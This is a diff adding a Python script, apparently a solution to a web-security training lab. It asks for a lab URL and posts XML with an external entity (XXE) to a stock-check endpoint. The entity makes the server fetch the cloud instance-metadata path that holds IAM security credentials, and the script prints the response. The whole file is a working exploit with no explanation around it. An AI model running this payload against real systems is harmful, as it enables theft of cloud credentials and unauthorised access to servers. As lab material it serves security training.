@@ -1,0 +1,20 @@
+import requests
+
+session = requests.session()
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+stock_url = f"{base_url}/product/stock"
+
+xml_body = """<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE test [ <!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/iam/security-credentials/"> ]>
+<stockCheck>
+    <productId>&xxe;</productId>
+    <storeId>1</storeId>
+</stockCheck>"""
+
+response = session.post(stock_url, data=xml_body.encode("utf-8"),
+                        headers={"Content-Type": "application/xml"}, timeout=10)
+
+print(f"[*] Status: {response.status_code}")
+print(f"[*] Length: {len(response.text)}")
+print("[*] Raw response:")
+print(response.text[:1000])
